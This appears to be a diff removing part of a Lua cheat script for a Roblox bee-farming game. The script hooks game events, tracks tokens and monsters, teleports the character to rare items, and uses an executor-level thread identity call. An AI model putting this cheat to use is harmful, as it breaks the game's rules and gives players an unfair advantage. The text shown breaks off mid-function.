-setmetatable(cfg, { __index = function(t, k) local v = auto() rawset(t, k, v) return v end })
-local state = setmetatable({ rares = {} }, { __index = function() return nil end })
-local tokenFilter, tracked
-local threads, threadCount = { list = {} }, 0
-local connections = { list = {} }
-function connections:Add(name, c) if self.list[name] then self.list[name]:Disconnect() end self.list[name] = c return c end
-function connections:Get(name) return self.list[name] end
-function connections:Remove(name) if self.list[name] then self.list[name]:Disconnect() self.list[name] = nil end end
-local function secureCall(fn, _, ...) if type(fn) ~= "function" then return nil end local ok, v = pcall(fn, ...) if ok then return v end end
-local discord = { stats = auto(), Send = function() end }
-local gameApi = { Quests = { Get = function() return nil end }, Cache = function() return nil end, Event = function() end }
-local questData, buffs, cache, pathLinks = auto(), {}, auto(), {}
-local removelinks, pathNodes = {}, {}
-local function stopMovement() end
-local function saveCfg() saveConfig() end
-local logger = { log = function(t) Logger.info("[Detect] " .. tostring(t)) end }
-local ui = { Notify = function(a, b) Logger.warn("[" .. tostring(a) .. "] " .. tostring(b)) end }
-local function getRootPart() local c = localPlayer.Character return c and c:FindFirstChild("HumanoidRootPart") end
-local function distanceTo(p) local r = getRootPart() return r and (r.Position - p).Magnitude or math.huge end
-local availableFields, currentField = {}, nil
-local zones = workspace:FindFirstChild("FlowerZones")
-for _, z in ipairs(zones and zones:GetChildren() or {}) do availableFields[z.Name] = true end
-local function getFieldAt(point)
-	local params = RaycastParams.new()
-	params.FilterDescendantsInstances = { workspace.FlowerZones }
-	params.FilterType = Enum.RaycastFilterType.Include
-	local hit = workspace:Raycast(point - Vector3.new(0, 35, 0), Vector3.new(0, 50, 0), params)
-	if hit and hit.Instance.Parent.Name == "FlowerZones" then return hit.Instance end
-end
-local findMeteor
-local function findMatch(list, text, byKey)
-	if not byKey then
-		for _, item in ipairs(list) do
-			if not string.find(text, item, 1, true) then
-				continue
-			end
-			return item
-		end
-	else
-		for k in pairs(list) do
-			if not string.find(text, k, 1, true) then
-				continue
-			end
-			return k
-		end
-	end
-end
-tokenFilter = {
-		ignored = {
-			AquaWave = true,
-			BeamShot = true,
-			BeesmasLightsFallingStar = true,
-			Bubble = true,
-			BubbleBloatCollect = true,
-			CCRocket = true,
-			CCRocketCrosshairs = true,
-			CCRocketCrosshairsOld = true,
-			DiamondDrain = true,
-			EggShield = true,
-			FallingCoal = true,
-			FallingCoconut = true,
-			FallingSnowflake = true,
-			FallingStar = true,
-			FieldRectPulses = true,
-			FieldStar = true,
-			GoldenRake = true,
-			GummyStar = true,
-			Gummyball = true,
-			HoneyHammer = true,
-			InspireStar = true,
-			JellyBeanToss = true,
-			KickableCoconut = true,
-			KickedComboCoconut = true,
-			LocalFlames = true,
-			MechsquitoShot = true,
-			MythicMeteor = true,
-			OrbExplode = true,
-			PartyPopper = true,
-			PetalShuriken = true,
-			PluckedPetal = true,
-			PopStar = true,
-			PorcelainDipperAbility = true,
-			PuffshroomSporeThrow = true,
-			RectPulse = true,
-			RingPulse = true,
-			ScorchingStar = true,
-			SnowballThrow = true,
-			SnowflakeBreeze = true,
-			SpotlightBeam = true,
-			StarSaw = true,
-			StarShowerGuide = true,
-			StickerTokenBeam = true,
-			SweepArch = true,
-			Triangulate = true,
-			WaterRipple = true,
-		},
-		dupedmap = {
-			["rbxassetid://1472425802"] = "dupedbear",
-			["rbxassetid://1472580249"] = "dupedbear",
-			["rbxassetid://1472532912"] = "dupedbear",
-			["rbxassetid://2032949183"] = "dupedbear",
-			["rbxassetid://1472491940"] = "dupedbear",
-			["rbxassetid://1489734171"] = "dupedbear",
-			["rbxassetid://1837410537"] = "dupedbear",
-			["http://www.roblox.com/asset/?id=5877939956"] = "dupedsmiley",
-		},
-		list = {},
-		LocalFX = function(owner, effectName, effectData)
-			if effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "Make" or effectData.Player ~= localPlayer then
-				if effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "Touch" then
-					if not ((effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "TurnPurple") and (effectName ~= "PrecisionPopUp" or effectData.Player ~= localPlayer) or cfg.antilag.precise) then
-						return true
-					end
-
-					if effectName == "CogSawProjectile" then
-						local sawEntry = { Start = effectData.Pos1, End = effectData.Pos2 }
-						threadCount += 1
-						tracked.cogsaws[sawEntry] = true
-
-						threads.list[threadCount] = NiroTrack.delay(effectData.EndTime - workspace.ServerTime.Value, function()
-							if tracked then
-								tracked.cogsaws[sawEntry] = nil
-							end
-						end)
-
-						return true
-					end
-
-					if not (effectName == "LocalTargetPracticeBeam" or effectName == "Precise Shot" or effectName == "PrecisionPopUp") then
-						if not cfg.antilag.particles then
-							return true
-						end
-
-						if not (effectName ~= "Bubble" or effectData.Action ~= "Spawn") then
-							local bubbleEntry = { Name = true, ID = effectData.ID, Position = effectData.Pos, Gold = effectData.Gold }
-							threadCount += 1
-							tracked.bubbles[effectData.ID] = bubbleEntry
-
-							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
-								if tracked then
-									tracked.bubbles[effectData.ID] = nil
-								end
-							end)
-						elseif not (effectName ~= "Bubble" or effectData.Action ~= "Pop") then
-							tracked.bubbles[effectData.ID] = nil
-						elseif effectName ~= "FallingCoconut" or effectData.Target ~= localPlayer and not effectData.Combo then
-							if (effectName == "FallingStar" or effectName == "BeesmasLightsFallingStar") and effectData.Target == localPlayer then
-								local showerEntry = { Name = true, Position = effectData.Pos, Start = os.time() }
-								threadCount += 1
-								tracked.showers[showerEntry] = true
-
-								threads.list[threadCount] = NiroTrack.delay(2, function()
-									if tracked then
-										tracked.showers[showerEntry] = nil
-									end
-								end)
-							elseif not (effectName ~= "LocalFlames" or effectData.A ~= "N" or effectData.PID ~= localPlayer.UserId) then
-								local flameEntry = tracked.flames[effectData.P]
-
-								if not flameEntry then
-									local flameData = {
-										Name = true,
-										Position = effectData.P,
-										Size = 1.4 + 0.35 * (math.min(effectData.T, 6) - 1) / 5,
-										T = math.min(effectData.T, 6),
-										Dark = effectData.D,
-									}
-
-									tracked.flames[effectData.P] = flameData
-									threadCount += 1
-
-									threads.list[threadCount] = NiroTrack.delay(flameData.T, function()
-										if not (not tracked or flameData.Dark) then
-											tracked.flames[effectData.P] = nil
-										end
-									end)
-
-									threadCount += 1
-
-									threads:Add(threadCount, function()
-										while not (not task.wait(1) or not tracked) do
-											if not tracked.flames[effectData.P] then
-												break
-											end
-											flameData.T = flameData.T - 1
-											flameData.Size = 1.4 + 0.35 * (flameData.T - 1) / 5
-										end
-									end)
-								else
-									threadCount += 1
-									flameEntry.Dark = effectData.D
-									flameEntry.T = math.min(effectData.T, 6)
-
-									threads.list[threadCount] = NiroTrack.delay(flameEntry.T, function()
-										if tracked then
-											tracked.flames[effectData.P] = nil
-										end
-									end)
-								end
-							elseif effectName == "MythicMeteor" then
-								local meteorEntry = { Name = true, Position = effectData.Pos, Size = Vector2.new(effectData.Radius, 0) }
-								threadCount += 1
-								tracked.meteors[meteorEntry] = true
-
-								threads.list[threadCount] = NiroTrack.delay(effectData.FallDuration, function()
-									if tracked then
-										tracked.meteors[meteorEntry] = nil
-									end
-								end)
-							elseif not (effectName ~= "FieldStar" or not ((effectData.Action == "Make" or effectData.Action == "Destroy") and effectData.Type == "Guiding Star")) then
-								tracked.guiding[effectData.Zone] = effectData.Action == "Make" and 1 or nil
-							elseif effectName ~= "PluckedPetal" then
-								if not owner.ignored[effectName] then
-									return true
-								end
-							else
-								local petalEntry = { Name = true, ZoneName = effectData.ZoneName, Position = effectData.GoalPos }
-								threadCount += 1
-								tracked.petals[petalEntry] = true
-
-								threads.list[threadCount] = NiroTrack.delay(effectData.Duration, function()
-									if tracked then
-										tracked.petals[petalEntry] = nil
-									end
-								end)
-							end
-						elseif effectData.Radius == 20 then
-							local trackedEntry = { Name = true, Position = effectData.Pos }
-
-							if state.coconuts then
-								state.coconuts = state.coconuts + 1
-							end
-
-							threadCount += 1
-							tracked.crabcoconuts[trackedEntry] = os.time()
-
-							threads.list[threadCount] = NiroTrack.delay(2.6, function()
-								if tracked then
-									tracked.crabcoconuts[trackedEntry] = nil
-								end
-							end)
-						elseif effectData.Radius ~= 13 or not effectData.Friendly or not effectData.Combo or not cfg.autofarm.farmcombococonuts then
-							if not (effectData.Radius ~= 13 or not effectData.Friendly) then
-								local coconutEntry = { Name = true, Position = effectData.Pos, Start = os.time() }
-								threadCount += 1
-								tracked.coconuts[coconutEntry] = true
-
-								threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
-									if tracked then
-										tracked.coconuts[coconutEntry] = nil
-									end
-								end)
-							end
-						else
-							local comboCoconutEntry = { Name = true, Position = effectData.Pos, Points = effectData.Points }
-							threadCount += 1
-							tracked.combococonuts[comboCoconutEntry] = true
-
-							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
-								if tracked then
-									tracked.combococonuts[comboCoconutEntry] = nil
-								end
-							end)
-						end
-					end
-				else
-					local preciseEntry = tracked.precise2[effectData.ID]
-
-					if preciseEntry then
-						preciseEntry.Touched = true
-					end
-
-					if not cfg.antilag.precise then
-						return true
-					end
-				end
-			else
-				tracked.precise2[effectData.ID] = { Name = true, ID = effectData.ID, Position = effectData.Pos, Mark = effectData.Mark }
-				tracked.precisegroup[effectData.ID] = effectData.FEID
-				threadCount += 1
-
-				threads.list[threadCount] = NiroTrack.delay(2.5, function()
-					if tracked then
-						tracked.precise2[effectData.ID] = nil
-						tracked.precisegroup[effectData.ID] = nil
-					end
-				end)
-
-				if not cfg.antilag.precise then
-					return true
-				end
-			end
-		end,
-		ClientCall = function(callName, callArg)
-			if callName == "CompleteQuest" or callName == "CompleteQuestFromPool" then
-				setthreadidentity(8)
-				local stats = discord.stats
-				stats["Quests Done"] = stats["Quests Done"] + 1
-				local questInfo = callName == "CompleteQuest" and secureCall(gameApi.Quests.Get, nil, callArg)
-				local displayName = callName == "CompleteQuest" and questInfo and questInfo.DisplayName or callArg
-				local npc = callName == "CompleteQuest" and questInfo and questInfo.NPC or callArg
-				local v122 = callName == "CompleteQuestFromPool" and gameApi:Cache({ "Totals", "QuestPoolCounts", npc }) or npc == "Black Bear" and table.find(questData.blackbear, displayName) or npc == "Mother Bear" and table.find(questData.motherbear, displayName) or npc == "Panda Bear" and table.find(questData.pandabear, displayName) or npc == "Science Bear" and table.find(questData.sciencebear, displayName) or npc == "Dapper Bear" and table.find(questData.dapperbear, displayName) or npc == "Spirit Bear" and table.find(questData.spiritbear, displayName) or 0
-
-				if callName == "CompleteQuestFromPool" then
-					local lastQuestName = gameApi:Cache({ "Quests", "PoolLastQuests", npc })
-					local lastQuest = secureCall(gameApi.Quests.Get, nil, lastQuestName)
-					displayName = lastQuest.DisplayName or lastQuest.Name
-				end
-
-				discord.Send(string.gsub(string.gsub(displayName, npc .. ": ", ""), "Bear 2", "Bear"), (npc == "Polar Bear" and "Polar Power: " .. string.gsub(buffs.PolarBear.Text, "x", "") .. " <:PolarPower:1290695100439072798>" or "Total " .. string.gsub(npc, "Bear 2", "Bear") .. " Quests: " .. v122) .. "\nTimestamp: <t:" .. os.time() .. ":R>")
-			end
-		end,
-		StationSpawn = function(stationData)
-			tracked.marks[stationData.Id] = { Position = stationData.Model.Base.Position, Size = Vector2.new(stationData.Radius, 0) }
-			local now = os.clock()
-
-			while not stationData.Model:FindFirstChild("Sign") and os.clock() - now < 1 do
-				RunService.Heartbeat:Wait()
-			end
-
-			if not (not tracked or stationData.Model.Sign.FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749") then
-				tracked.precisemark[stationData.Id] = true
-			end
-		end,
-		TokenSpawn = function(tokenData)
-			if not cfg.detected.fastraretween or not (not state.stop and not state.fasttween and not state.stopfasttween and not (not state.rares[string.match(tokenData.Icon, "%d+")] and (not state.rares.Sticker or not tokenData.Rainbow))) then
-				if tokenData.Icon ~= "rbxassetid://1629547638" then
-					local tokenEntry = { Name = true, Position = tokenData.Pos, Rainbow = tokenData.Rainbow, Icon = tokenData.Icon }
-					threadCount += 1
-					tracked.tokens[tokenEntry] = true
-
-					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
-						if tracked then
-							tracked.tokens[tokenEntry] = nil
-						end
-					end)
-				else
-					local tokenEntry = { Name = true, Position = tokenData.Pos, Rainbow = tokenData.Rainbow, Icon = tokenData.Icon }
-					threadCount += 1
-					tracked.tokenlink[tokenEntry] = true
-
-					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
-						if tracked then
-							tracked.tokenlink[tokenEntry] = nil
-						end
-					end)
-				end
-			else
-				local distance = distanceTo(tokenData.Pos)
-				local tween = TweenService:Create(getRootPart(), TweenInfo.new(distance / 200, Enum.EasingStyle.Linear, Enum.EasingDirection.Out), { CFrame = CFrame.new(tokenData.Pos) })
-				stopMovement()
-				state.fasttween = true
-				tween:Play()
-				threadCount += 1
-
-				threads:Add(threadCount, function()
-					tween.Completed:Wait()
-					task.wait(distance > 200 and 0.3 or 0.1)
-					state.fasttween = nil
-				end)
-			end
-		end,
-		DupedTokenSpawn = function(owner, tokenData)
-			local tokenEntry = { Name = true, ID = tokenData.ID, Position = tokenData.Pos, Icon = tokenData.Icon, Start = os.clock() }
-			local listName = owner.dupedmap[tokenData.Icon] or "dupedtokens"
-			tracked[listName][tokenData.ID] = tokenEntry
-			threadCount += 1
-
-			threads.list[threadCount] = NiroTrack.delay(tokenData.EndTime - workspace.ServerTime.Value, function()
-				if tracked then
-					tracked[listName][tokenData.ID] = nil
-				end
-			end)
-		end,
-		DupedTokenDestroy = function(tokenId)
-			tracked.dupedbear[tokenId] = nil
-			tracked.dupedsmiley[tokenId] = nil
-			tracked.dupedtokens[tokenId] = nil
-		end,
-		DupedTokenCharge = function(tokenId)
-			local tokenEntry = tracked.dupedbear[tokenId] or tracked.dupedsmiley[tokenId] or tracked.dupedtokens[tokenId]
-
-			if tokenEntry then
-				tokenEntry.ChargeStart = os.clock()
-			end
-		end,
-		DupedTokenUncharge = function(tokenId)
-			local tokenEntry = tracked.dupedbear[tokenId] or tracked.dupedsmiley[tokenId] or tracked.dupedtokens[tokenId]
-
-			if tokenEntry then
-				tokenEntry.ChargeStart = nil
-			end
-		end,
-	}
-local function startTracking()
-	tracked = {
-		antfire = {},
-		aphids = {},
-		avoid = {},
-		balloons = {},
-		blooms = {},
-		bubbles = {},
-		clouds = {},
-		cococrab = {},
-		coconuts = {},
-		combococonuts = {},
-		commando = {},
-		crabcoconuts = {},
-		dupedbear = {},
-		dupedsmiley = {},
-		dupedtokens = {},
-		fireflies = {},
-		flames = {},
-		fuzzbombs = {},
-		guiding = {},
-		grenades = {},
-		kingbeetle = {},
-		leaves = {},
-		marks = {},
-		meteors = {},
-		mobs = {},
-		petals = {},
-		planters = {},
-		precise = {},
-		precise2 = {},
-		precisegroup = {},
-		precisemark = {},
-		puffshrooms = {},
-		puppyball = {},
-		showers = {},
-		slots = {},
-		snowbear = {},
-		sprinklers = {},
-		sprouts = {},
-		stickers = {},
-		stumpsnail = {},
-		triangulate = {},
-		tunnelbear = {},
-		totems = {},
-		tokenlink = {},
-		tokens = {},
-		stickbug = {},
-		stickbugtext = {},
-		giftedvicious = {},
-		vicious = {},
-		windy = {},
-		windymob = {},
-		cogs = {},
-		mech = {},
-		cogturrets = {},
-		cogsaws = {},
-		goldcogs = {},
-		megamech = {},
-		partycog = {},
-		partymech = {},
-		partycogturret = {},
-		partymegamech = {},
-	}
-
-	if workspace:FindFirstChild("Collectibles") then
-		local function v69(target)
-			local distance = distanceTo(target)
-			local tween = TweenService:Create(getRootPart(), TweenInfo.new(distance / 200, Enum.EasingStyle.Linear, Enum.EasingDirection.Out), { CFrame = CFrame.new(target) })
-			stopMovement()
-			logger.log("Collecting rare item")
-			state.fasttween = true
-			tween:Play()
-			tween.Completed:Wait()
-			task.wait(distance > 200 and 0.3 or 0.1)
-			state.fasttween = nil
-		end
-
-		connections:Add("collectibles", workspace.Collectibles.ChildAdded:Connect(function(n)
-			local u = n.FrontDecal.Texture
-
-			if cfg.detected.fastraretween and not state.stop and not state.fasttween and not state.stopfasttween and (state.rares[string.match(u, "%d+")] or state.rares.Sticker and n:FindFirstChild("Spots")) then
-				v69(n.Position)
-			elseif u == "rbxassetid://1629547638" then
-				tracked.tokenlink[n] = true
-			else
-				tracked.tokens[n] = true
-			end
-		end))
-
-		connections:Add("collectibles2", workspace.Collectibles.ChildRemoved:Connect(function(n)
-			tracked.tokenlink[n] = nil
-			tracked.tokens[n] = nil
-		end))
-	end
-
-	local slotIcons = {
-		["rbxassetid://3690982763"] = "sprinkler",
-		["rbxassetid://3012679515"] = "coconut",
-		["rbxassetid://2863122826"] = "microconverter",
-		["rbxassetid://2863468407"] = "fielddice",
-		["rbxassetid://1838129169"] = "gumdrops",
-		["rbxassetid://2314214749"] = "stinger",
-	}
-
-	for _, child in ipairs(localPlayer.PlayerGui.ScreenGui.PlayerActivesGui:GetChildren()) do
-		threadCount += 1
-
-		connections:Add(threadCount, child.ChildAdded:Connect(function(n)
-			if n.Name == "ProtoTile" then
-				local H = slotIcons[n.Stage.IconLabel.Image]
-
-				if H then
-					tracked.slots[H] = child
-				end
-			end
-		end))
-
-		threadCount += 1
-
-		connections:Add(threadCount, child.ChildRemoved:Connect(function(n)
-			if n.Name == "ProtoTile" then
-				local l = slotIcons[n.Stage.IconLabel.Image]
-
-				if l then
-					tracked.slots[l] = nil
-				end
-			end
-		end))
-
-		local ProtoTile = child:FindFirstChild("ProtoTile")
-
-		if ProtoTile then
-			local slotName = slotIcons[ProtoTile.Stage.IconLabel.Image]
-
-			if slotName then
-				tracked.slots[slotName] = child
-			end
-		end
-	end
-
-	connections:Add("planters", workspace.Planters.ChildAdded:Connect(function(child)
-		if child.Name == "PlanterBulb" then
-			if child:FindFirstChild("Gui Attach") then
-				local textLabel = child["Gui Attach"]["Planter Gui"].Bar.TextLabel
-
-				table.insert(tracked.planters, {
-					field = getFieldAt(child.Position).Name,
-					position = child.Position,
-					name = string.match(textLabel.Text, "(.+)%s%("),
-					puffshrooms = child.PuffshroomSpores,
-					percent = child.GrowthPercent,
-					textLabel = textLabel,
-				})
-			end
-		end
-	end))
-
-	connections:Add("planters2", workspace.Planters.ChildRemoved:Connect(function(child)
-		if child.Name == "PlanterBulb" then
-			if child:FindFirstChild("Gui Attach") then
-				local planterName = string.match(child["Gui Attach"]["Planter Gui"].Bar.TextLabel.Text, "(.+)%s%(")
-
-				for i, planter in ipairs(tracked.planters) do
-					if planter.name == planterName then
-						table.remove(tracked.planters, i)
-						break
-					end
-				end
-			end
-		end
-	end))
-
-	for _, child in ipairs(workspace.Planters:GetChildren()) do
-		if not (child.Name ~= "PlanterBulb" or not child:FindFirstChild("Gui Attach")) then
-			local textLabel = child["Gui Attach"]["Planter Gui"].Bar.TextLabel
-			local field = getFieldAt(child.Position)
-
-			if field then
-				table.insert(tracked.planters, {
-					field = field.Name,
-					position = child.Position,
-					name = string.match(textLabel.Text, "(.+)%s%("),
-					puffshrooms = child.PuffshroomSpores,
-					percent = child.GrowthPercent,
-					textLabel = textLabel,
-				})
-			end
-		end
-	end
-
-	do
-		local bossMobKeys = {
-			["Coconut Crab (Lvl 12)"] = "cococrab",
-			["King Beetle (Lvl 7)"] = "kingbeetle",
-			["Stump Snail (Lvl 6)"] = "stumpsnail",
-			["Tunnel Bear (Lvl 9)"] = "tunnelbear",
-		}
-
-		local mobTrackers = {
-			Aphid = tracked.aphids,
-			Stick = tracked.stickbug,
-			Snowbear = tracked.snowbear,
-			["Windy Bee"] = tracked.windymob,
-			["Commando Chick"] = tracked.commando,
-			["Gifted Vicious"] = tracked.giftedvicious,
-			Vicious = tracked.vicious,
-		}
-
-		connections:Add("monsters", workspace.Monsters.ChildAdded:Connect(function(child)
-			local name = child.Name
-			local bossKey = bossMobKeys[name]
-
-			if not bossKey then
-				if name ~= "Mondo Chick (Lvl 8)" then
-					for k, mobTable in pairs(mobTrackers) do
-						if not string.find(name, k, 1, true) then
-							continue
-						end
-						mobTable[child] = true
-						return
-					end
-
-					tracked.mobs[child] = true
-				else
-					tracked.mondo = child
-				end
-			else
-				tracked[bossKey][child] = true
-			end
-		end))
-
-		connections:Add("monsters2", workspace.Monsters.ChildRemoved:Connect(function(child)
-			local name = child.Name
-			local bossKey = bossMobKeys[name]
-
-			if not bossKey then
-				if name ~= "Mondo Chick (Lvl 8)" then
-					for k, mobTable in pairs(mobTrackers) do
-						if not string.find(name, k, 1, true) then
-							continue
-						end
-						mobTable[child] = nil
-						return
-					end
-
-					tracked.mobs[child] = nil
-				else
-					tracked.mondo = nil
-				end
-			else
-				tracked[bossKey][child] = nil
-			end
-		end))
-
-		for _, child in ipairs(workspace.Monsters:GetChildren()) do
-			local name = child.Name
-			local bossKey = bossMobKeys[name]
-
-			if not bossKey then
-				if name ~= "Mondo Chick (Lvl 8)" then
-					local matched = nil
-
-					for k, mobTable in pairs(mobTrackers) do
-						UIPadding2 = k
-
-						if string.find(name, UIPadding2, 1, true) then
-							mobTable[child] = true
-							matched = true
-							break
-						end
-					end
-
-					if not matched then
-						tracked.mobs[child] = true
-					end
-				else
-					tracked.mondo = child
-				end
-			else
-				tracked[bossKey][child] = true
-			end
-		end
-	end
-
-	connections:Add("particles", workspace.Particles.ChildAdded:Connect(function(n)
-		local L = n.Name
-
-		if L == "WarningDisk" then
-			if cfg.autofarm.farmmeteorshowers and RunService.Heartbeat:Wait() and n.BrickColor.Name == "Royal purple" then
-				tracked.meteors[n] = true
-			end
-
-			if n.Size.X < 10 and cfg.autofarm.farmshowers then
-				tracked.showers[n] = os.time()
-			elseif n.Size.X > 38 then
-				tracked.crabcoconuts[n] = os.time()
-
-				if state.coconuts then
-					state.coconuts += 1
-				end
-			elseif n.Size.X > 20 and n.Size.X < 40 and (cfg.autofarm.farmcoconuts or cfg.autofarm.farmcombococonuts or cfg.convert.coconut) then
-				if n:FindFirstChild("GuiAttach") then
-					tracked.combococonuts[n] = true
-				else
-					tracked.coconuts[n] = os.time()
-					local P
-
-					P = n.ChildAdded:Connect(function(l)
-						if l.Name == "GuiAttach" then
-							tracked.coconuts[n] = nil
-							tracked.combococonuts[n] = true
-							P:Disconnect()
-						end
-					end)
-
-					task.wait(0.25)
-
-					if P then
-						P:Disconnect()
-					end
-				end
-			elseif n.Size.X == 10 and cfg.combat.killvicious then
-				tracked.avoid[n] = 8
-			end
-		elseif L == "AreaRing" and cfg.autofarm.farmmarks then
-			tracked.marks[n] = true
-		elseif L == "Bubble" and (cfg.autofarm.farmbubbles or cfg.autofarm.autopopstar or cfg.face.bubbles or cfg.face.gbubbles) then
-			tracked.bubbles[n] = true
-		elseif L == "Crosshair" and not state.precise and (cfg.autofarm.farmprecise or cfg.autofarm.farmprecisemark or cfg.convert.standInPrecise) then
-			tracked.precise[n] = true
-		elseif L == "DustBunnyInstance" and cfg.autofarm.farmfuzzbombs then
-			tracked.fuzzbombs[n] = true
-		elseif L == "Guiding Star" and cfg.autofarm.autoguidingstar then
-			tracked.guiding[n] = true
-		elseif L == "Grenade" and (cfg.combat.killcommando or cfg.combat.commandohelp) then
-			tracked.grenades[n] = true
-		elseif L == "Triangle" and cfg.autofarm.farmtriangulate then
-			tracked.triangulate[n] = true
-		elseif L == "Spinner" and cfg.stickbug.enabled then
-			if n:FindFirstChild("Part") then
-				tracked.avoid[n.Part] = 20
-			else
-				local P
-
-				P = n.ChildAdded:Connect(function(l)
-					if l.Name == "Part" then
-						tracked.avoid[n.Part] = 20
-						P:Disconnect()
-					end
-				end)
-
-				task.wait(0.25)
-
-				if P then
-					P:Disconnect()
-				end
-			end
-		elseif L == "StickBugTotem" and cfg.stickbug.enabled then
-			tracked.totems[n] = true
-		elseif L == "PollenHealthBar" and cfg.stickbug.enabled then
-			tracked.stickbugtext[n] = true
-		elseif (L == "Gust" or L == "TornadoInstance") and cfg.combat.killwindy then
-			tracked.avoid[n] = 22
-		elseif L == "PetalPart" and (cfg.autofarm.farmpetals or cfg.autoquest.blooms) then
-			tracked.petals[n] = true
-		end
-	end))
-
-	connections:Add("particles2", workspace.Particles.ChildRemoved:Connect(function(n)
-		local H = n.Name
-
-		if H == "WarningDisk" then
-			if n.BrickColor.Name == "Royal purple" then
-				tracked.meteors[n] = nil
-			end
-
-			if n.Size.X < 10 then
-				tracked.showers[n] = nil
-			elseif n.Size.X > 38 then
-				tracked.crabcoconuts[n] = nil
-			elseif n.Size.X > 20 and n.Size.X < 40 then
-				tracked.combococonuts[n] = nil
-				tracked.coconuts[n] = nil
-			elseif n.Size.X == 10 then
-				task.wait(2)
-
-				if tracked then
-					tracked.avoid[n] = nil
-				end
-			end
-		elseif H == "AreaRing" then
-			tracked.marks[n] = nil
-		elseif H == "Bubble" then
-			tracked.bubbles[n] = nil
-		elseif H == "Crosshair" and not state.precise then
-			tracked.precise[n] = nil
-		elseif H == "DustBunnyInstance" then
-			tracked.fuzzbombs[n] = nil
-		elseif H == "Guiding Star" then
-			tracked.guiding[n] = nil
-		elseif H == "Grenade" then
-			tracked.grenades[n] = nil
-		elseif H == "Triangle" then
-			tracked.triangulate[n] = nil
-		elseif H == "Spinner" then
-			tracked.avoid[n.Part] = nil
-		elseif H == "StickBugTotem" then
-			tracked.totems[n] = nil
-		elseif H == "PollenHealthBar" then
-			tracked.stickbugtext[n] = nil
-		elseif H == "Gust" or H == "TornadoInstance" then
-			tracked.avoid[n] = nil
-		elseif H == "PetalPart" then
-			tracked.petals[n] = nil
-		end
-	end))
-
-	watchBalloons = function(enable)
-		if not enable or connections:Get("balloons") then
-			if not enable and not cfg.autofarm.farmballoons2 and not cfg.face.balloons and not cfg.face.gballoons then
-				connections:Cancel("balloons")
-				connections:Cancel("balloons2")
-			end
-		else
-			local FieldBalloons = workspace.Balloons:FindFirstChild("FieldBalloons")
-			if not FieldBalloons then
-				return
-			end
-
-			connections:Add("balloons", FieldBalloons.ChildAdded:Connect(function(child)
-				tracked.balloons[child] = true
-			end))
-
-			connections:Add("balloons2", FieldBalloons.ChildRemoved:Connect(function(child)
-				tracked.balloons[child] = nil
-			end))
-
-			for _, child in ipairs(FieldBalloons:GetChildren()) do
-				tracked.balloons[child] = true
-			end
-		end
-	end
-
-	watchClouds = function(enable)
-		if not enable or connections:Get("clouds") then
-			if not enable and not cfg.combat.killwindy and not cfg.autofarm.farmclouds then
-				connections:Cancel("clouds")
-				connections:Cancel("clouds2")
-			end
-		else
-			connections:Add("clouds", workspace.Clouds.ChildAdded:Connect(function(child)
-				tracked.clouds[child] = true
-			end))
-
-			connections:Add("clouds2", workspace.Clouds.ChildRemoved:Connect(function(child)
-				tracked.clouds[child] = nil
-			end))
-
-			for _, child in ipairs(workspace.Clouds:GetChildren()) do
-				tracked.clouds[child] = true
-			end
-		end
-	end
-
-	watchDupedTokens = function(enable)
-		if not enable or connections:Get("dupedtokens") then
-			if not enable and not cfg.autoquest.dupedtokens and not cfg.autofarm.farmdupedtokens then
-				connections:Cancel("dupedtokens")
-				connections:Cancel("dupedtokens2")
-			end
-		else
-			local DupedTokens = workspace.Camera:FindFirstChild("DupedTokens")
-			if not DupedTokens then
-				return
-			end
-
-			connections:Add("dupedtokens", DupedTokens.ChildAdded:Connect(function(child)
-				local FrontDecal = child:FindFirstChild("FrontDecal")
-
-				if not FrontDecal or not (FrontDecal.Texture == "rbxassetid://1472425802" or FrontDecal.Texture == "rbxassetid://1472580249" or FrontDecal.Texture == "rbxassetid://1472532912" or FrontDecal.Texture == "rbxassetid://2032949183" or FrontDecal.Texture == "rbxassetid://1472491940" or FrontDecal.Texture == "rbxassetid://1489734171" or FrontDecal.Texture == "rbxassetid://1837410537") then
-					if not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=5877939956" then
-						tracked.dupedtokens[child] = { decal = FrontDecal, time = os.clock() }
-					else
-						tracked.dupedsmiley[child] = os.clock()
-					end
-				else
-					tracked.dupedbear[child] = os.clock()
-				end
-			end))
-
-			connections:Add("dupedtokens2", DupedTokens.ChildRemoved:Connect(function(child)
-				tracked.dupedbear[child] = nil
-				tracked.dupedsmiley[child] = nil
-				tracked.dupedtokens[child] = nil
-			end))
-		end
-	end
-
-	watchStations = function(enable)
-		if not enable or connections:Get("stations") then
-			if not enable and not cfg.autofarm.farmprecise and not cfg.autofarm.farmprecisemark and not cfg.convert.standInPrecise then
-				connections:Cancel("stations")
-				connections:Cancel("stations2")
-			end
-		else
-			local Stations = workspace:FindFirstChild("Stations")
-			if not Stations then
-				return
-			end
-
-			connections:Add("stations", Stations.ChildAdded:Connect(function(child)
-				local Sign = child:FindFirstChild("Sign")
-
-				if not Sign then
-					local connection = nil
-
-					connection = child.ChildAdded:Connect(function(child2)
-						if child2.Name == "Sign" then
-							local FrontDecal = child2:FindFirstChild("FrontDecal")
-
-							if not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749" then
-								local connection2 = nil
-
-								connection2 = child2.ChildAdded:Connect(function(child3)
-									if child3.Name == "FrontDecal" then
-										if child3.Texture == "http://www.roblox.com/asset/?id=8173559749" then
-											tracked.precisemark[child] = true
-										end
-
-										connection2:Disconnect()
-									end
-								end)
-							else
-								tracked.precisemark[child] = true
-							end
-
-							connection:Disconnect()
-						end
-					end)
-				else
-					local FrontDecal = Sign:FindFirstChild("FrontDecal")
-
-					if not (not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749") then
-						tracked.precisemark[child] = true
-					end
-				end
-			end))
-
-			connections:Add("stations2", Stations.ChildRemoved:Connect(function(child)
-				tracked.precisemark[child] = nil
-			end))
-		end
-	end
-
-	watchAlerts = function(enable)
-		if not (not enable or connections:Get("alert")) then
